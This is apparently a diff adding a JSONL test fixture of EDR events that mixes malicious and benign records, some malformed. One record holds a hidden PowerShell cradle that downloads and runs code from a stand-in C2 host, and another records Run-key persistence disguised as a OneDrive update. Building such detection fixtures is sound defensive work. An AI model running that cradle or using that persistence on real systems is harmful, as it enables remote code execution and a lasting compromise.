@@ -1,0 +1,6 @@
+{"observed_at": "2026-11-05T01:00:00Z", "source_type": "edr", "event": {"source": "edr", "event_type": "process_start", "hostname": "workstation-77", "src_ip": "203.0.113.9", "user": "alice", "title": "powershell cradle forged connection", "process": "powershell.exe", "command_line": "powershell -nop -w hidden -c iex(iwr http://c2.evil-cdn.example/stage1)"}}
+{"observed_at": "2026-11-05T01:01:40Z", "source_type": "edr", "event": {"source": "edr", "event_type": "registry_write", "hostname": "workstation-77", "src_ip": "203.0.113.9", "user": "alice", "title": "run-key persistence added", "registry_key": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveUpdate"}}
+{"observed_at": "2026-11-05T00:10:00Z", "source_type": "edr", "event": {"source": "edr", "event_type": "process_start", "hostname": "workstation-77", "src_ip": "203.0.113.9", "user": "alice", "title": "morning maintenance task"}}
+{"observed_at": "2026-11-05T01:02:30Z", "source_type": "edr", "event": {"source": "edr", "event_type": "process_start", "hostname": "workstation-88", "src_ip": "198.51.100.77", "user": "svc_backup", "title": "benign backup job"}}
+{"source_type": "edr", "event": {"source": "edr", "event_type": "health", "hostname": "workstation-77", "title": "agent heartbeat"}}
+{"observed_at": "2026-11-05T01:05:00Z", "source_type": "edr", "event": {"source": "edr",
